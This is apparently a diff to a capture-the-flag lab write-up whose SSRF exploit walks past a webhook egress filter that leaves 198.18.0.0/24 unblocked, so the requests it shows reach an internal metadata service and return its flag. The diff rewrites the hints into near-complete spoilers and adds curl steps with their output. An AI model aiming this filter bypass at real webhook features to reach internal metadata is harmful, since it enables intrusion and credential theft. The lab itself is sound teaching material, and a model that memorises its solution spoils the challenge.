@@ -7,13 +7,13 @@
 These are the challenge's hints from CTFd, smallest first. Open one, try again, and only then open the next: everything after this section gives the solution away.
 
 ??? tip "Hint 1 (20 points in CTFd)"
-    Not every internal address is on the list.
+    The webhook filter's refused ranges are `BLOCKED` in `services/api/app/egress.py`. The cell's address range and its metadata service, `opsmeta`, are in `player/generated/cell-values.yaml`.
 
 ??? tip "Hint 2 (50 points in CTFd)"
-    Read the list of refused ranges and find what's missing.
+    The cell lives in `198.18.0.0/24`, a range reserved for benchmarking (RFC 2544). It is not in `BLOCKED`, so the filter lets the metadata service at `198.18.0.10` through.
 
 ??? tip "Hint 3 (100 points in CTFd)"
-    Look at ranges reserved for benchmarks and tests.
+    Make a webhook with the URL `http://198.18.0.10/latest/flag` and press **Send test**. The first 64 bytes of the answer hold the flag.
 
 <dl class="finding">
 <dt>Finding</dt><dd>F9</dd>
@@ -68,14 +68,26 @@ opsmeta:
 
 ## Normal behaviour
 
-Sign in as Mila (see [Welcome](00-welcome.md)):
+### Sign in as Mila
+
+Take Mila's password from her notes ([Welcome](00-welcome.md)) and trade it for a session token.
+The next commands send that token along:
 
 ```bash
 PIPELYN=http://pipelyn.localhost:8080
 MILA_PASSWORD=$(sed -n 's/^- Password: //p' player/generated/notes-mila.md)
 MILA=$(curl -s "$PIPELYN/api/v1/auth/login" -H 'Content-Type: application/json' \
   -d "{\"email\": \"mila@hoppa.ctf\", \"password\": \"$MILA_PASSWORD\"}" | jq -r .token)
+echo "token: ${MILA:0:16}..."
 ```
+
+```text
+token: eyJhbGciOiJIUzI1...
+```
+
+If it says `null`, the password did not arrive: run the commands in the lab's folder.
+
+### Send a test webhook
 
 A small helper creates a webhook, sends its test, prints the result and deletes it again:
 
@@ -95,7 +107,11 @@ hook_test http://catcher:9000/hook
 {"status":200,"body":"{\"logged\": true, \"id\": 19}","elapsed_ms":3}
 ```
 
-The catcher, an external host, is reached. Internal addresses are refused before anything is sent:
+The catcher, an external host, is reached, and the answer's first bytes come back.
+
+### Try internal addresses
+
+Internal addresses are refused before anything is sent:
 
 ```bash
 hook_test http://169.254.169.254/latest/flag
@@ -110,6 +126,8 @@ hook_test http://localhost:8000/
 ```
 
 ## Exploit
+
+### Reach the metadata service
 
 The list blocks the RFC 1918 ranges, loopback and link-local, the ranges an SSRF filter is usually
 tested with. The cell uses `198.18.0.0/24`. That range is reserved for benchmarking (RFC 2544), and
@@ -126,7 +144,11 @@ hook_test http://198.18.0.10/latest/
 {"status":200,"body":"flag\nhostname\nlocal-ipv4\ncell-cidr","elapsed_ms":2}
 ```
 
-The metadata service answers and lists its documents. Read the flag:
+The metadata service answers and lists its documents. One is called `flag`.
+
+### Read the flag
+
+Ask for that document:
 
 ```bash
 hook_test http://198.18.0.10/latest/flag
